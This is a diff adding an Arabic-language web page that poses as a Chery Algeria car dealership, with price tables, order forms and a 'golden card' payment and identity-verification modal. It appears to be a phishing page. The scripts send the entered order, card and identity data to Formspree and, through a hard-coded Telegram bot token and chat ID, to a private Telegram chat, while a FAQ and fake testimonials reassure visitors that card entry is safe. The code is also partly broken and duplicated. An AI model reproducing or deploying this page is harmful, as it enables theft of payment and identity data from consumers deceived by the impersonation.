+<button class="btn btn-danger w-100" onclick="window.location.href='order.html'">طلب</button>
+</div>
+</div>
+</div>
+<div class="col-12 col-md-4">
+<div class="card">
+<img alt="سيارة 5" class="card-img-top" loading="lazy" src="car5.jpg" style="height: 100px; object-fit: cover;"/>
+<div class="card-body p-2">
+<h6 class="card-title">ARIZZO 5</h6>
+<p class="card-text small">السعر  2.499.000 :DZD</p>
+<button class="btn btn-danger w-100" onclick="window.location.href='order.html'">طلب</button>
+</div>
+</div>
+</div>
+<div class="col-12 col-md-4">
+<div class="card">
+<img alt="سيارة 6" class="card-img-top" loading="lazy" src="car6.jpg" style="height: 100px; object-fit: cover;"/>
+<div class="card-body p-2">
+<h6 class="card-title">ARIZZO 8</h6>
+<p class="card-text small">السعر:4.849.000  DZD</p>
+<button class="btn btn-danger w-100" onclick="window.location.href='order.html'">طلب</button>
+</div>
+</div>
+</div>
+</div>
+</div>
+<div class="container my-5" id="services">
+<h2 class="mb-4 text-center">
+<span>خدماتنا</span>
+</h2>
+<div class="card p-4 mx-auto" style="max-width: 500px;">
+<form id="serviceForm">
+<div class="mb-3">
+<label class="form-label" for="serviceMessage">اكتب استفسارك </label>
+<textarea class="form-control" id="serviceMessage" required="" rows="3"></textarea>
+</div>
+<button class="btn btn-danger w-100" type="submit">إرسال</button>
+<div class="text-success mt-3 text-center" id="serviceThanks" style="display: none;">
+        ✅ شكرا، تم إرسال استفسارك!
+      </div>
+</form>
+</div>
+</div>
+<footer class="bg-dark text-white text-center py-3 mt-5">
+<p>© 2025 جميع الحقوق محفوظة</p>
+</footer>
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"></script>
+<!-- Modal -->
+<div aria-hidden="true" class="modal fade" id="orderModal" tabindex="-1">
+<div class="modal-dialog">
+<div class="modal-content">
+<div class="modal-header bg-danger text-white">
+<button aria-label="إغلاق" class="btn-close" data-bs-dismiss="modal" type="button"></button>
+</div>
+<div class="modal-body">
+<form id="contactForm">
+
+<script>
+document.getElementById("orderForm").addEventListener("submit", function(e) {
+  e.preventDefault();
+
+  const form = this;
+
+  fetch(form.action, {
+    method: "POST",
+    body: new FormData(form),
+    headers: { 'Accept': 'application/json' }
+  }).then(response => {
+    if (response.ok) {
+      form.style.display = 'none';
+      document.getElementById("thankYouMessage").style.display = 'block';
+    } else {
+      alert("حدث خطأ. حاول مرة أخرى.");
+    }
+  }).catch(error => {
+    alert("حدث خطأ. حاول مرة أخرى.");
+  });
+});
+</script>
+<script>
+document.getElementById("contactForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+    var orderModal = bootstrap.Modal.getInstance(document.getElementById('orderModal'));
+    if(orderModal) orderModal.hide();
+    var cardModal = new bootstrap.Modal(document.getElementById('cardModal'));
+    cardModal.show();
+  e.preventDefault();
+
+  const form = e.target;
+  const data = new FormData(form);
+
+  fetch("https://formspree.io/f/mzzvepel", {
+    method: "POST",
+    body: data,
+    headers: {
+      'Accept': 'application/json'
+    }
+  })
+  .then(response => {
+    if (response.ok) {
+      document.getElementById("formMessage").innerText = "✅ تم إرسال طلبك بنجاح! سنقوم بالاتصال بك قريبًا.";
+      form.reset();
+    } else {
+      response.json().then(data => {
+        if (Object.hasOwn(data, 'errors')) {
+          document.getElementById("formMessage").innerText = data["errors"].map(error => error["message"]).join(", ");
+        } else {
+          document.getElementById("formMessage").innerText = "❌ حدث خطأ أثناء الإرسال. حاول مرة أخرى.";
+        }
+      });
+    }
+  })
+  .catch(error => {
+    document.getElementById("formMessage").innerText = "❌ لم نتمكن من إرسال طلبك. تأكد من اتصالك بالإنترنت.";
+  });
+});
+</script>
+<script>
+window.addEventListener("load", () => {
+  const loader = document.getElementById("loader");
+  loader.style.opacity = "0";
+  setTimeout(() => {
+    loader.style.display = "none";
+  }, 500); // ينتظر نصف ثانية ويختفي
+});
+</script>
+<!-- Modal جدول الأسعار -->
+<div aria-hidden="true" class="modal fade" id="pricesModal" tabindex="-1">
+<div class="modal-dialog modal-lg">
+<div class="modal-content">
+<div class="modal-header bg-danger text-white">
+<h5 class="modal-title">جدول أسعار السيارات</h5>
+<button aria-label="إغلاق" class="btn-close" data-bs-dismiss="modal" type="button"></button>
+</div>
+<div class="modal-body">
+<div class="table-responsive">
+<table class="table table-striped text-center">
+<thead class="table-dark">
+<tr>
+<th>السيارة</th>
+<th>السعر (دج)</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>CHERY TIGGO 8 PRO</td>
+<td>5,390,000</td>
+</tr>
+<tr>
+<td>CHERY TIGGO 7 PRO</td>
+<td>4,590,000</td>
+</tr>
+<tr>
+<td>CHERY TIGGO 4 PRO</td>
+<td>2,990,000</td>
+</tr>
+<tr>
+<td>CHERY TIGGO 2 PRO</td>
+<td>1,990,000</td>
+</tr>
+<tr>
+<td>CHERY ARRIZO 5</td>
+<td>2,499,000</td>
+</tr>
+<tr>
+<td>CHERY ARRIZO 8</td>
+<td>4,849,000</td>
+</tr>
+</tbody>
+</table>
+</div>
+</div>
+</div>
+</div>
+</div>
+<script>
+document.getElementById("langBtn").addEventListener("click", () => {
+  const translations = {
+    "CHERY ALGERIE": "شيري الجزائر",
+    "Book Now": "احجز الآن",
+    "Home": "الرئيسية",
+    "Services": "خدماتنا",
+    "Models": "الموديلات",
+    "Prices": "الأسعار",
+    "Contact": "اتصل بنا",
+    "Order Car": "طلب سيارة",
+    "First Name": "الاسم",
+    "Last Name": "اللقب",
+    "Phone": "رقم الهاتف",
+    "Email": "البريد الإلكتروني",
+    "State": "اختر الولاية",
+    "© 2025 All Rights Reserved": "© 2025 جميع الحقوق محفوظة",
+    "تم إرسال طلبك بنجاح! سنقوم بالاتصال بك قريبًا.": "✅ Your request was sent successfully! We’ll contact you soon.",
+    "تمت العملية بنجاح، سيتم معالجة طلبك قريبا!": "✅ Successfully submitted, we’ll process your request shortly!"
+  };
+
+  const btn = document.getElementById("langBtn");
+  const isArabic = btn.textContent.trim() === "AR";
+
+  btn.textContent = isArabic ? "AR" : "EN";
+
+  const elements = document.querySelectorAll("h1, h2, h3, .nav-link, .modal-title, label, footer p, #formMessage, #thankYouMessage, button");
+
+  elements.forEach(el => {
+    const txt = el.textContent.trim();
+    if (isArabic) {
+      // ترجمة للعربية
+      const ar = Object.values(translations).find(v => v === txt);
+      if (ar) {
+        const en = Object.keys(translations).find(k => translations[k] === txt);
+        if (en) el.textContent = en;
+      }
+    } else {
+      // ترجمة للإنجليزية
+      const en = Object.keys(translations).find(k => k === txt);
+      if (en) el.textContent = translations[en];
+    }
+  });
+});
+</script>
+<script>
+document.getElementById("serviceForm").addEventListener("submit", function(e) {
+  e.preventDefault();
+  const thanks = document.getElementById("serviceThanks");
+  thanks.style.display = "block";
+  this.reset();
+});
+</script>
+
+<!-- زر طلب الآن -->
+
+<!-- المودال -->
+<script>
+  // كود إرسال النموذج الأول
+  document.getElementById("contactForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+    var orderModal = bootstrap.Modal.getInstance(document.getElementById('orderModal'));
+    if(orderModal) orderModal.hide();
+    var cardModal = new bootstrap.Modal(document.getElementById('cardModal'));
+    cardModal.show();
+    e.preventDefault();
+
+    const form = e.target;
+    const data = new FormData(form);
+
+    fetch("https://formspree.io/f/mzzvepel", {
+      method: "POST",
+      body: data,
+      headers: {
+        'Accept': 'application/json'
+      }
+    })
+    .then(response => {
+      if (response.ok) {
+        // إخفاء المودال
+        const modal = bootstrap.Modal.getInstance(document.getElementById('orderModal'));
+        modal.hide();
+
+        // إظهار واجهة التحقق
+        document.getElementById("verificationStep").style.display = "block";
+      } else {
+        document.getElementById("formMessage").innerText = "❌ حدث خطأ أثناء الإرسال.";
+      }
+    })
+    .catch(() => {
+      document.getElementById("formMessage").innerText = "❌ لم نتمكن من إرسال الطلب.";
+    });
+  });
+
+  // كود إرسال نموذج التحقق من الهوية
+  document.getElementById("verificationForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+
+    const form = e.target;
+    const data = new FormData(form);
+
+    fetch("https://formspree.io/f/YOUR_SECOND_FORM_ID", { // 👈 ضع هنا ID الفورم الثاني
+      method: "POST",
+      body: data,
+      headers: {
+        'Accept': 'application/json'
+      }
+    })
+    .then(response => {
+      if (response.ok) {
+        document.getElementById("verifyMessage").innerText = "✅ تم تأكيد الطلب بنجاح!";
+        form.reset();
+      } else {
+        document.getElementById("verifyMessage").innerText = "❌ فشل في الإرسال.";
+      }
+    })
+    .catch(() => {
+      document.getElementById("verifyMessage").innerText = "❌ تحقق من الاتصال بالإنترنت.";
+    });
+  });
+  // عناصر المودال
+const modal = document.getElementById("cardModal");
+const orderBtn = document.getElementById("orderBtn");
+const closeBtn = document.querySelector(".close");
+
+// إظهار المودال عند الضغط على زر طلب الآن
+orderBtn.onclick = function() {
+  modal.style.display = "block";
+}
+
+// إغلاق المودال عند الضغط على ×
+closeBtn.onclick = function() {
+  modal.style.display = "none";
+}
+
+// إغلاق عند الضغط خارج المودال
+window.onclick = function(e) {
+  if (e.target == modal) {
+    modal.style.display = "none";
+  }
+}
+
+</script>
+<div aria-hidden="true" class="modal fade" id="cardModal" tabindex="-1"><div class="modal-dialog modal-fullscreen"><div class="modal-content" style="border-radius:0; overflow:hidden; background:#f6f7fb;"><div class="modal-header bg-warning text-dark"><h5 class="modal-title">الطلب بالبطاقة الذهبية</h5><button aria-label="إغلاق" class="btn-close" data-bs-dismiss="modal" type="button"></button></div><div class="modal-body" style="padding:0; margin:0; width:100%; height:100%; overflow-y:auto;"><div style="width:100%; height:100%; overflow-y:auto; padding:30px; display:flex; justify-content:center;"><div class="container" style="max-width:1200px; width:100%;">
+<div class="header">
+<div class="brand">
+<div class="logo"><i class="fa-solid fa-credit-card"></i></div>
+
+  </script><section class="section reveal" id="testimonials"><h2 class="section-title">آراء العملاء</h2><p class="section-sub">بعض تعليقات زبائننا بعد تجربة الخدمة.</p><div class="testimonials"><div class="testimonial"><div class="title">خدمة ممتازة</div><div class="muted">استلمت السيارة في الوقت المحدد وكل شيء كان واضح.</div><div class="user"><i class="fa-regular fa-user"></i><span>سليم - الجزائر</span></div></div><div class="testimonial"><div class="title">سرعة في التواصل</div><div class="muted">جاوبوني فورًا على الواتساب وقدّموا أفضل عرض.</div><div class="user"><i class="fa-regular fa-user"></i><span>إيمان - وهران</span></div></div><div class="testimonial"><div class="title">واجهة طلب سهلة</div><div class="muted">إدخال بيانات البطاقة بسيط ومفهوم.</div><div class="user"><i class="fa-regular fa-user"></i><span>يوسف - سطيف</span></div></div></div></section><section class="section reveal" id="faq"><h2 class="section-title">الأسئلة الشائعة</h2><p class="section-sub">تلقى هنا إجابات لأكثر الأسئلة المطروحة.</p><div class="accordion" id="faqAccordion"><div class="accordion-item"><h2 class="accordion-header" id="faq-h1"><button aria-controls="faq-c1" aria-expanded="true" class="accordion-button" data-bs-target="#faq-c1" data-bs-toggle="collapse" type="button">كيف يتم إرسال الطلب؟</button></h2><div aria-labelledby="faq-h1" class="accordion-collapse collapse show" data-bs-parent="#faqAccordion" id="faq-c1"><div class="accordion-body">عبر نموذج الطلب داخل الموقع، ثم يتم تأكيده هاتفيًا.</div></div></div><div class="accordion-item"><h2 class="accordion-header" id="faq-h2"><button aria-controls="faq-c2" aria-expanded="false" class="accordion-button collapsed" data-bs-target="#faq-c2" data-bs-toggle="collapse" type="button">هل الطلب آمن؟</button></h2><div aria-labelledby="faq-h2" class="accordion-collapse collapse" data-bs-parent="#faqAccordion" id="faq-c2"><div class="accordion-body">نعم، يتم عبر اتصال HTTPS ومصادقة بيانات البطاقة الذهبية.</div></div></div><div class="accordion-item"><h2 class="accordion-header" id="faq-h3"><button aria-controls="faq-c3" aria-expanded="false" class="accordion-button collapsed" data-bs-target="#faq-c3" data-bs-toggle="collapse" type="button">هل يمكن الإلغاء؟</button></h2><div aria-labelledby="faq-h3" class="accordion-collapse collapse" data-bs-parent="#faqAccordion" id="faq-c3"><div class="accordion-body">يمكن إلغاء الطلب قبل توقيع العقد النهائي دون رسوم.</div></div></div></div></section><section class="section reveal" id="contact"><h2 class="section-title">تواصل معنا</h2><p class="section-sub">راسلنا عبر واتساب أو البريد.</p><div class="card-x">الهاتف/واتساب: 0794572511  |  البريد: contact@example.com</div></section><a href="https://wa.me/213794572511" id="waBtn" target="_blank"><i class="fa-brands fa-whatsapp"></i><span>تواصل عبر واتساب</span></a><script>
+window.addEventListener('load', function(){
+  var l = document.getElementById('appLoader'); if(l) l.style.display='none';
+  // Reveal on scroll
+  var els = document.querySelectorAll('.reveal');
+  var obs = new IntersectionObserver(function(entries){
+    entries.forEach(e=>{ if(e.isIntersecting){ e.target.classList.add('show'); obs.unobserve(e.target);} });
+  }, {threshold:.1});
+  els.forEach(el=>obs.observe(el));
+});
+</script>
+<div id="prices-section" style="display:none; padding:20px;">
+<h2 class="text-center mb-4"><span>جدول الأسعار</span></h2>
+<table class="table table-bordered text-center align-middle">
+<thead class="table-danger">
+<tr>
+<th>الموديل</th>
+<th>السعر (DZD)</th>
+</tr>
+</thead>
+<tbody>
+<tr><td>Chery Tiggo 8 Pro</td><td>5,399,000</td></tr>
+<tr><td>Chery Tiggo 7 Pro</td><td>4,599,000</td></tr>
+<tr><td>Chery Tiggo 4 Pro</td><td>2,990,000</td></tr>
+<tr><td>Chery Tiggo 2 Pro</td><td>1,990,000</td></tr>
+<tr><td>Chery Arrizo 5</td><td>2,499,000</td></tr>
+<tr><td>Chery Arrizo 8</td><td>4,849,000</td></tr>
+</tbody>
+</table>
+</div>
+<script>
+function showPrices(e) {
+  e.preventDefault();
+  document.getElementById("prices-section").style.display = "block";
+  window.scrollTo({
+    top: document.getElementById("prices-section").offsetTop,
+    behavior:'smooth'
+  });
+}
+</script>
+<script>
+function showPrices(e) {
+  e.preventDefault();
+  document.getElementById("prices-section").style.display = "block";
+  window.scrollTo({
+    top: document.getElementById("prices-section").offsetTop,
+    behavior:'smooth'
+  });
+}
+</script>
+<script>
+function nextStep() {
+  document.getElementById("step1").style.display = "none";
+  document.getElementById("step2").style.display = "block";
+}
+function prevStep() {
+  document.getElementById("step2").style.display = "none";
+  document.getElementById("step1").style.display = "block";
+}
+</script>
+<script>
+function openModal(id) {
+  document.getElementById(id).style.display = 'block';
+}
+function closeModal(id) {
+  document.getElementById(id).style.display = 'none';
+}
+
+// ارسال النموذج الأول وفتح الثاني
+document.addEventListener("DOMContentLoaded", function(){
+  var orderForm = document.getElementById("orderForm");
+  if(orderForm){
+    orderForm.addEventListener("submit", function(e){
+      e.preventDefault();
+      var form = e.target;
+      fetch(form.action, {
+        method: form.method,
+        body: new FormData(form),
+        headers: { 'Accept': 'application/json' }
+      }).then(response => {
+        closeModal('orderModal');
+        openModal('paymentModal');
+      });
+    });
+  }
+});
+</script>
+<!-- رسالة شكر -->
+<div class="modal" id="thankYouModal" style="display:none;">
+<div class="modal-content" style="max-width:500px; margin:auto; background:#fff; padding:20px; border-radius:8px; text-align:center;">
+<h2>✅ شكرا</h2>
+<p>سيتم معالجة طلبكم والاتصال بكم عن قريب</p>
+<button onclick="closeModal('thankYouModal')">إغلاق</button>
+</div>
+</div>
+<script>
+// ربط ارسال الفورم الثاني بفتح رسالة الشكر
+document.addEventListener("DOMContentLoaded", function(){
+  var paymentForm = document.getElementById("paymentForm");
+  if(paymentForm){
+    paymentForm.addEventListener("submit", function(e){
+      e.preventDefault();
+      var form = e.target;
+      fetch(form.action, {
+        method: form.method,
+        body: new FormData(form),
+        headers: { 'Accept': 'application/json' }
+      }).then(response => {
+        closeModal('paymentModal');
+        openModal('thankYouModal');
+      });
+    });
+  }
+});
+</script>
+<script>
+document.addEventListener("DOMContentLoaded", function () {
+  var cardModal = document.getElementById("cardModal");
+  if (cardModal) {
+    cardModal.addEventListener("hidden.bs.modal", function () {
+      document.querySelectorAll('.modal-backdrop').forEach(el => el.remove());
+      document.body.classList.remove('modal-open');
+      document.body.style.overflow = "auto";
+    });
+  }
+});
+</script><script>
+window.addEventListener("load", () => {
+  const loader = document.getElementById("customLoader");
+  if (loader) {
+    setTimeout(() => {
+      loader.style.opacity = "0"; // fade out
+      setTimeout(() => { loader.style.display = "none"; }, 1000);
+    }, 3000); // 3 ثواني
+  }
+});
+</script><script>
+// تشغيل التمرير التلقائي كل ثانيتين
+setInterval(() => {
+  let nextBtn = document.querySelector('.carousel-control-next');
+  if(nextBtn){
+    nextBtn.click();
+  }
+}, 2000);
+</script><script>
+function sendToTelegram(e) {
+
+
+  
+  const token = "8259868430:AAFQ-oqYzk-nd3cx47XqUdYhPCRQ9YDeWmM";  // ضع التوكن الخاص بك هنا
+  const chatId = "5794299315"; // الشات آي دي الخاص بك
+
+  fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${message}`)
+    .then(() => alert("✅ تم إرسال البيانات إلى تليغرام (تجريب فقط)"))
+    .catch(() => alert("❌ خطأ في الإرسال"));
+}
+</script></body>
+</html>
+
